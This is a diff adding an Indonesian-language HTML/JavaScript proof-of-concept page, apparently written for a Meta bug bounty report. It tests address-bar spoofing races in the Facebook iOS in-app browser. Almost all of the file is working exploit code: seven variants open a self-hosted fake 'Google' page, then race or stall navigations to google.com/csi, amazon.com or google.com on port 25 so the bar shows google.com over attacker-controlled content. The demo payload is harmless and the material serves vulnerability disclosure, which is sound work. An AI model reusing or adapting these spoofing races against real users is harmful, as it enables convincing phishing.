@@ -1,0 +1,441 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark">
+<title>Lab Race iOS — Adaptasi Teknik Android</title>
+<!--
+  AUTHORIZED RESEARCH PoC
+  Konteks : Meta Bug Bounty, laporan #1028403566843320 (follow-up incomplete fix #699975203019493)
+  Sumber  : teknik race milik user yang JALAN di Android (Chromium WebView) tapi mati di iOS:
+            buka child di URL sendiri (?fake, same-origin) -> hop amazon -> saat commit
+            terdeteksi (exception baca href) -> langsung tembak /csi -> bar Chromium update
+            saat navigasi MULAI (provisional) sementara konten lama masih tampak.
+  Diagnosa iOS: (1) WKWebView + patch = bar hanya update saat COMMIT, bukan saat start;
+            (2) interupsi Android terlambat (menunggu exception = amazon sudah commit);
+            (3) jalur script location.href mungkin satu-satunya yang dibungkus patch.
+  Adaptasi: R1 replika 1:1 (A/B vs Android), R2 interupsi PRA-commit dengan jeda,
+            R7 langsung /csi tanpa hop, R6 baseline stop,
+            R3/R4/R5 = HIPOTESIS KUNCI: user-activation di dalam child same-origin
+            (tap -> navigasi) mungkin satu-satunya jalur yang membuat bar iOS update
+            saat START; kalau target-nya HANG (R4), tidak ada commit yang menimpa konten.
+  Batasan : payload HANYA halaman demo "This is NOT Google!" — tanpa form kredensial,
+            tanpa exfiltration, tanpa penargetan pengguna nyata.
+-->
+<style>
+:root{--bg:#0f1115;--panel:#171b23;--line:#2a3040;--txt:#e8eaf0;--dim:#9aa3b2;--ok:#3ddc84;--err:#ff5c69;--warn:#ffb84d;--info:#6ab7ff;--acc:#9b7dff}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;font-size:clamp(14px,2.7vw,16px);line-height:1.55;padding:0 0 40px}
+.wrap{max-width:720px;margin:0 auto;padding:clamp(12px,3.5vw,24px)}
+.banner{background:#2b1d02;border:1px solid #8a6a1c;color:#ffd479;border-radius:10px;padding:10px 14px;font-size:clamp(12px,2.6vw,13.5px);margin-bottom:16px}
+h1{font-size:clamp(18px,4.6vw,26px);margin:0 0 6px}
+h2{font-size:clamp(15px,3.6vw,19px);margin:24px 0 8px;color:var(--acc)}
+h2:first-of-type{margin-top:14px}
+.sub{color:var(--dim);font-size:clamp(12px,2.8vw,14px);margin:0 0 8px}
+ol{padding-left:20px;margin:6px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.legend{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0 4px;color:var(--dim);font-size:clamp(11.5px,2.6vw,13.5px);display:grid;gap:6px}
+.cfg{display:flex;gap:12px;flex-wrap:wrap;align-items:center;border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.cfg label{display:flex;align-items:center;gap:6px}
+.cfg select,.cfg input{background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:8px;padding:6px 8px;font-size:clamp(13px,3vw,15px)}
+.cfg input{width:110px}
+.btn{display:block;width:100%;text-align:left;background:var(--panel);color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:7px 0;font-size:clamp(13px,2.9vw,15px);cursor:pointer}
+.btn:active{background:#1f2533}
+.tag{display:inline-block;font-size:10.5px;letter-spacing:.4px;color:var(--acc);border:1px solid var(--acc);border-radius:6px;padding:0 6px;margin-right:8px;vertical-align:1px}
+.btn small{display:block;color:var(--dim);font-size:clamp(11px,2.5vw,12.5px);margin-top:2px}
+.row{display:flex;gap:8px}
+.row .btn{flex:1}
+#log{background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:10px 12px;max-height:46vh;overflow:auto;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:clamp(11px,2.5vw,13px);white-space:pre-wrap;word-break:break-word}
+.l-ok{color:var(--ok)}.l-err{color:var(--err)}.l-warn{color:var(--warn)}.l-info{color:var(--info)}.l-dim{color:var(--dim)}
+textarea{width:100%;background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px;font-family:ui-monospace,monospace;font-size:12px;line-height:1.5}
+#notes{min-height:250px;margin:8px 0 4px}
+#copyout{min-height:140px;margin-top:10px;display:none}
+code{color:var(--info)}
+@media (max-width:640px){.row{flex-direction:column}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="banner"><b>AUTHORIZED RESEARCH</b> — PoC untuk laporan Meta Bug Bounty #1028403566843320. Gunakan hanya untuk pengujian Anda sendiri; jangan diarahkan ke pengguna nyata.</div>
+  <h1>Lab Race iOS</h1>
+  <p class="sub">Adaptasi teknik race Android Anda: child dibuka di URL sendiri (<code>?fake</code>, same-origin) sehingga opener bisa memantau & menembak. Untuk iOS ditambah jalur <b>user-activation di dalam child</b> — satu-satunya jalur yang mungkin membuat bar WKWebView update saat navigasi MULAI.</p>
+
+  <h2>Cara pakai</h2>
+  <ol>
+    <li>Upload ke GitHub Pages, buka lewat in-app browser FB iOS, rekam layar sebelum tap.</li>
+    <li><b>R1 dulu</b> (replika Android 1:1) sebagai pembanding, lalu <b>R2</b> dengan jeda 30ms (variasikan 80/150).</li>
+    <li><b>R3/R4/R5</b>: child fake terbuka — TAP di area putih (R3) atau link <b>B hang</b>/<b>C form</b> di footer. Amati BAR PERSIS saat tap. Tekan BACK untuk kembali ke lab.</li>
+    <li><b>R6</b> baseline terakhir.</li>
+    <li><b>Definisi spoof: bar = google.com PADA SAAT konten fake masih tampil.</b> Catat persis isi bar untuk tiap varian.</li>
+  </ol>
+
+  <h2>Cara membaca log</h2>
+  <div class="legend">
+    <div><span class="l-ok">R4 menang</span> — bar update saat tap dan tidak pernah commit (hang) → spoof bertahan ±60-75s = bypass iOS baru.</div>
+    <div><span class="l-warn">R1/R2/R7: bar tidak berubah</span> — bar iOS memang hanya update saat commit untuk navigasi script; hop amazon tidak menolong.</div>
+    <div><span class="l-info">R3/R5: bar update saat tap lalu berubah lagi</span> — jalur user-activation hidup; tinggal cari target yang tidak commit (→ R4).</div>
+    <div><span class="l-err">exception baca href</span> — child sudah cross-origin (commit terjadi); di iOS ini terjadi SEBELUM bar sempat menampilkan apa pun.</div>
+  </div>
+
+  <h2>Parameter</h2>
+  <div class="cfg">
+    <label>Jeda interupsi
+      <select id="delay">
+        <option value="30" selected>30 ms</option>
+        <option value="80">80 ms</option>
+        <option value="150">150 ms</option>
+      </select>
+    </label>
+    <label>Port hang <input id="port" type="number" inputmode="numeric" min="1" max="65535" value="25"></label>
+  </div>
+
+  <h2>Varian uji</h2>
+  <div id="variants"></div>
+
+  <div class="row">
+    <button class="btn" id="b-stop">Stop semua timer</button>
+    <button class="btn" id="b-copy">Salin log</button>
+  </div>
+  <div class="row">
+    <button class="btn" id="b-clear">Bersihkan log</button>
+    <button class="btn" id="b-payload">Lihat payload (#payload)</button>
+  </div>
+  <textarea id="copyout" readonly spellcheck="false"></textarea>
+
+  <h2>Templat catatan hasil (isi manual)</h2>
+  <textarea id="notes" spellcheck="false">
+LAPORAN #1028403566843320 - hasil LAB RACE iOS
+App/versi : Facebook iOS [versi persis]
+Perangkat : [model] / iOS [versi persis]
+Tanggal uji :
+
+R1 replika Android   : bar persisnya: ___ | konten: ___
+R2 interupsi @30ms   : bar persisnya: ___ | konten: ___
+R2 interupsi @80ms   : bar persisnya: ___ | konten: ___
+R7 langsung /csi     : bar persisnya: ___ | konten: ___
+R3 tap -> /csi       : bar SAAT tap: ___ | konten: ___
+R4 tap -> hang :__   : bar SAAT tap: ___ | konten: ___ | bertahan ___s
+R5 tap -> form /csi  : bar SAAT tap: ___ | konten: ___
+R6 open + stop       : bar persisnya: ___
+
+Kesimpulan :
+</textarea>
+  <div class="row">
+    <button class="btn" id="b-notes">Salin templat terisi</button>
+    <button class="btn" id="b-reset">Kembalikan templat</button>
+  </div>
+
+  <h2>Log</h2>
+  <div id="log"></div>
+</div>
+
+<script>
+'use strict';
+
+function payloadHTML() {
+  return '<div onclick="childCsi(event)" style="text-align:center;font-family:Arial,Helvetica,sans-serif;background:#fff;color:#202124;min-height:100vh;padding-top:60px;cursor:pointer;">'
+    + '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_160x56dp.png" alt="Google" style="margin-bottom:24px" onerror="this.style.display=\'none\'">'
+    + '<h1 style="color:#d93025;font-size:28px;margin:8px 0;">This is NOT Google!</h1>'
+    + '<p style="margin:6px 16px;">Halaman ini BUKAN google.com — seluruh konten di bawah kendali attacker.</p>'
+    + '<p style="color:#5f6368;">PoC #1028403566843320 · ditulis: ' + new Date().toISOString() + '</p>'
+    + '<p style="color:#b0b6bd;font-size:11px;">(tap di mana saja = uji R3)</p>'
+    + '</div>'
+    + '<div style="position:fixed;left:0;right:0;bottom:0;background:#f1f1f1;color:#5f6368;font:11px Arial,sans-serif;padding:6px 8px;text-align:left;">'
+    + 'Uji child: '
+    + '<a href="#" onclick="childCsi(event);return false" style="color:#1a73e8;margin:0 4px;">A /csi</a>'
+    + '<a href="#" onclick="childHang(event);return false" style="color:#1a73e8;margin:0 4px;">B hang</a>'
+    + '<a href="#" onclick="childForm(event);return false" style="color:#1a73e8;margin:0 4px;">C form</a>'
+    + '</div>';
+}
+
+/* ===== infrastruktur log (dipakai opener & child, localStorage sama) ===== */
+var t0 = Date.now();
+var logEl = null;
+var logs = [];
+try { logs = JSON.parse(localStorage.getItem('poclog7') || '[]') || []; } catch (e) { logs = []; }
+
+function save() { try { localStorage.setItem('poclog7', JSON.stringify(logs.slice(-600))); } catch (e) {} }
+function stamp() { return '[+' + ((Date.now() - t0) / 1000).toFixed(1) + 's] '; }
+function render(line) {
+  if (!logEl) return;
+  var s = document.createElement('div');
+  s.className = 'l-' + (line.c || 'dim');
+  s.textContent = line.t + line.m;
+  logEl.appendChild(s);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function log(msg, cls) {
+  var line = { t: stamp(), m: msg, c: cls || 'dim' };
+  logs.push(line);
+  if (logs.length > 600) logs = logs.slice(-600);
+  save();
+  render(line);
+}
+
+/* ===== fungsi child (dipanggil dari halaman fake via inline onclick) ===== */
+function childCsi(e) {
+  if (e && e.stopPropagation) e.stopPropagation();
+  log('CHILD: tap → location.assign(/csi) — user-activated', 'info');
+  location.assign('https://www.google.com/csi?poc=' + Date.now());
+}
+function childHang(e) {
+  if (e && e.stopPropagation) e.stopPropagation();
+  var p = parseInt(((location.search || '').match(/[?&]p=(\d+)/) || [])[1] || '25', 10);
+  log('CHILD: tap → location.assign(google.com:' + p + ' HANG) — user-activated', 'info');
+  location.assign('https://www.google.com:' + p + '/?poc=' + Date.now());
+}
+function childForm(e) {
+  if (e && e.preventDefault) e.preventDefault();
+  if (e && e.stopPropagation) e.stopPropagation();
+  log('CHILD: tap → form.submit() ke /csi — user-activated', 'info');
+  var f = document.createElement('form');
+  f.method = 'GET';
+  f.action = 'https://www.google.com/csi';
+  document.body.appendChild(f);
+  f.submit();
+}
+
+if (location.search.indexOf('fake') !== -1 || location.hash === '#payload') {
+  /* ===== mode CHILD / payload ===== */
+  document.body.innerHTML = payloadHTML();
+  document.title = 'Google';
+  var pp = ((location.search || '').match(/[?&]p=(\d+)/) || [])[1] || '25';
+  log('CHILD fake aktif (port hang=' + pp + ') — tap area putih = A /csi; footer: B hang, C form', 'warn');
+} else {
+
+/* ===== mode LAB (opener) ===== */
+logEl = document.getElementById('log');
+
+var timers = [];
+
+function getDelay() {
+  var d = parseInt(document.getElementById('delay').value, 10);
+  if (!d || d < 10) d = 30;
+  return d;
+}
+function getPort() {
+  var p = parseInt(document.getElementById('port').value, 10);
+  if (!p || p < 1 || p > 65535) { log('Port tidak valid — pakai 1-65535', 'err'); return null; }
+  return p;
+}
+function selfFakeURL() {
+  return location.origin + location.pathname + '?fake&p=' + (getPort() || 25);
+}
+function openFake(name, label) {
+  var w;
+  try { w = window.open(selfFakeURL(), name); } catch (e) { log(label + ' → open error: ' + e.name, 'err'); return null; }
+  if (!w) { log(label + ' → window.open NULL (popup diblokir)', 'err'); return null; }
+  return w;
+}
+function openWin(url, label) {
+  var w;
+  try { w = window.open(url); } catch (e) { log(label + ' → open error: ' + e.name, 'err'); return null; }
+  if (!w) { log(label + ' → window.open NULL (popup diblokir)', 'err'); return null; }
+  return w;
+}
+function csiURL() { return 'https://www.google.com/csi?poc=' + Date.now(); }
+
+/* slow() 1:1 dari teknik Android: 50 iframe amazon + busy-wait 100ms */
+function slow() {
+  for (var i = 0; i < 50; i++) {
+    var f = document.createElement('iframe');
+    f.src = 'https://www.amazon.com/';
+    f.style.display = 'none';
+    document.body.appendChild(f);
+  }
+  var start = performance.now();
+  while (performance.now() - start < 100) {}
+}
+
+/* R1 — replika Android 1:1 (alert & penimpaan body diganti log agar lab tetap hidup) */
+function r1() {
+  log('R1: replika Android 1:1 — ?fake → amazon → (exception) → /csi + slow()', 'info');
+  var w = openFake('r1', 'R1');
+  if (!w) return;
+  var t = setInterval(function () {
+    try {
+      var h = w.location.href;
+      if (h.indexOf('fake') !== -1) {
+        clearInterval(t);
+        log('R1: child ?fake loaded → slow() + navigasi amazon', 'info');
+        slow();
+        w.location.href = 'https://www.amazon.com/';
+        var z = setInterval(function () {
+          try { w.location.href; } catch (e) {
+            clearInterval(z);
+            log('R1: amazon SUDAH commit (exception baca href) → tembak /csi', 'warn');
+            w.location.href = csiURL();
+            log('R1 → AMATI: bar berubah ke google.com? konten apa yang tampak?', 'warn');
+          }
+        }, 5);
+        timers.push(z);
+      }
+    } catch (e2) {
+      clearInterval(t);
+      log('R1: polling child error ' + e2.name + ' (child cross-origin lebih cepat dari dugaan)', 'err');
+    }
+  }, 5);
+  timers.push(t);
+}
+
+/* R2 — interupsi PRA-commit: /csi ditembak SEBELUM amazon sempat commit */
+function r2() {
+  var d = getDelay();
+  log('R2: interupsi PRA-commit — ?fake → amazon → /csi @' + d + 'ms (tanpa menunggu exception)', 'info');
+  var w = openFake('r2', 'R2');
+  if (!w) return;
+  var t = setInterval(function () {
+    try {
+      var rs = w.document.readyState;
+      var h = w.location.href;
+      if (h.indexOf('fake') !== -1 && rs === 'complete') {
+        clearInterval(t);
+        log('R2: child ?fake complete → amazon + /csi @' + d + 'ms', 'info');
+        slow();
+        w.location.href = 'https://www.amazon.com/';
+        setTimeout(function () {
+          w.location.href = csiURL();
+          log('R2: /csi terkirim @' + d + 'ms — mungkin masih provisional. Bar?', 'warn');
+        }, d);
+      }
+    } catch (e) { clearInterval(t); log('R2: polling error ' + e.name, 'err'); }
+  }, 5);
+  timers.push(t);
+}
+
+/* R3 — user-activation dalam child: tap → /csi */
+function r3() {
+  log('R3: buka child fake → TAP area putih → /csi (user-activated)', 'info');
+  if (openFake('r3', 'R3')) log('R3 → TAP di mana saja pada halaman fake. Amati BAR PERSIS saat tap!', 'warn');
+}
+
+/* R4 — user-activation + HANG: tap → google.com:port (tidak pernah commit) */
+function r4() {
+  var p = getPort();
+  if (!p) return;
+  log('R4: buka child fake → TAP "B hang" → google.com:' + p + ' (hang, tidak pernah commit)', 'info');
+  if (openFake('r4', 'R4')) log('R4 → Kalau bar update saat tap DAN konten fake bertahan ±60-75s → spoof iOS berhasil. Rekam layar!', 'warn');
+}
+
+/* R5 — user-activation via form submit */
+function r5() {
+  log('R5: buka child fake → TAP "C form" → form submit ke /csi (jalur navigasi berbeda)', 'info');
+  if (openFake('r5', 'R5')) log('R5 → Form adalah jalur navigasi terpisah dari location.href — patch mungkin tidak membungkusnya.', 'warn');
+}
+
+/* R6 — baseline: open /csi + stop() pada jeda terpilih */
+function r6() {
+  var d = getDelay();
+  log('R6: baseline — open /csi → stop() @' + d + 'ms', 'info');
+  var w = openWin(csiURL(), 'R6');
+  if (!w) return;
+  setTimeout(function () {
+    try { w.stop(); log('R6: stop() @' + d + 'ms terkirim — bar diharapkan revert (perilaku lama)', 'info'); }
+    catch (e) { log('R6: stop error (sudah commit)', 'warn'); }
+  }, d);
+}
+
+/* R7 — ?fake → langsung /csi tanpa hop amazon */
+function r7() {
+  log('R7: ?fake → langsung /csi (tanpa hop amazon) + slow()', 'info');
+  var w = openFake('r7', 'R7');
+  if (!w) return;
+  var t = setInterval(function () {
+    try {
+      var h = w.location.href;
+      if (h.indexOf('fake') !== -1 && w.document.readyState === 'complete') {
+        clearInterval(t);
+        slow();
+        w.location.href = csiURL();
+        log('R7: /csi terkirim langsung setelah child siap — bar?', 'warn');
+      }
+    } catch (e) { clearInterval(t); log('R7: polling error ' + e.name, 'err'); }
+  }, 5);
+  timers.push(t);
+}
+
+var VARIANTS = [
+  { tag: 'RACE', title: 'R1 — Replika Android 1:1', desc: 'Teknik Anda persis (?fake → amazon → exception → /csi + slow). Pembanding A/B; di iOS diperkirakan bar tetap diam.', fn: function(){ r1(); } },
+  { tag: 'RACE', title: 'R2 — Interupsi PRA-commit (jeda terpilih)', desc: '/csi ditembak SEBELUM amazon commit (jeda 30/80/150ms) — menangkap fase provisional, bukan menunggu exception.', fn: function(){ r2(); } },
+  { tag: 'USER', title: 'R3 — Tap child → /csi (user-activated)', desc: 'Navigasi dipicu TAP pengguna di dalam child same-origin. Jalur user-activation mungkin satu-satunya yang membuat bar iOS update saat START.', fn: function(){ r3(); } },
+  { tag: 'USER', title: 'R4 — Tap child → google.com:port HANG (kunci)', desc: 'Kombinasi paling menjanjikan: bar update saat tap (user-activation) + tidak pernah commit (hang) → konten fake tak pernah ditimpa.', fn: function(){ r4(); } },
+  { tag: 'USER', title: 'R5 — Tap child → form submit ke /csi', desc: 'Jalur navigasi berbeda (form). Patch mungkin hanya membungkus location.href dari script.', fn: function(){ r5(); } },
+  { tag: 'BASE', title: 'R6 — Open /csi + stop() (baseline revert)', desc: 'Konfirmasi perilaku revert yang sudah dikenal, dengan jeda kecil.', fn: function(){ r6(); } },
+  { tag: 'RACE', title: 'R7 — ?fake → langsung /csi (tanpa amazon)', desc: 'Menguji apakah hop amazon yang membunuh iOS; langsung /csi setelah child siap.', fn: function(){ r7(); } }
+];
+
+var box = document.getElementById('variants');
+VARIANTS.forEach(function (v) {
+  var b = document.createElement('button');
+  b.className = 'btn';
+  b.innerHTML = '<span class="tag">' + v.tag + '</span>' + v.title + (v.desc ? '<small>' + v.desc + '</small>' : '');
+  b.addEventListener('click', function () {
+    try { v.fn(); } catch (e) { log(v.tag + ' → error: ' + e.name + ' (' + e.message + ')', 'err'); }
+  });
+  box.appendChild(b);
+});
+
+document.getElementById('b-stop').addEventListener('click', function () {
+  var n = timers.length;
+  timers.forEach(function (id) { clearInterval(id); });
+  timers.length = 0;
+  log('Semua timer dihentikan (' + n + ')', 'info');
+});
+
+document.getElementById('b-copy').addEventListener('click', function () {
+  var txt = logs.map(function (l) { return l.t + l.m; }).join('\n');
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Log tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+
+document.getElementById('b-clear').addEventListener('click', function () {
+  logs = [];
+  save();
+  logEl.innerHTML = '';
+  log('Log dibersihkan', 'info');
+});
+
+document.getElementById('b-payload').addEventListener('click', function () {
+  location.assign(location.origin + location.pathname + '#payload');
+});
+
+var NOTES_DEFAULT = document.getElementById('notes').value;
+document.getElementById('b-notes').addEventListener('click', function () {
+  var txt = document.getElementById('notes').value;
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Templat tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+document.getElementById('b-reset').addEventListener('click', function () {
+  document.getElementById('notes').value = NOTES_DEFAULT;
+  log('Templat dikembalikan ke awal', 'info');
+});
+
+logs.forEach(render);
+log('Lab race iOS dibuka · ' + new Date().toISOString(), 'info');
+log('UA: ' + navigator.userAgent, 'dim');
+log('Urutan: R1 (pembanding) → R2 @30ms → R3 → R4 (kunci) → R5 → R6 → R7. Catat PERSIS isi bar untuk tiap varian.', 'info');
+log('Kunci iOS: kalau R3/R4 bar tidak bergerak saat tap, bar WKWebView update hanya saat commit untuk SEMUA jalur — teknik Android tidak punya padanan iOS.', 'warn');
+
+}
+</script>
+</body>
+</html>
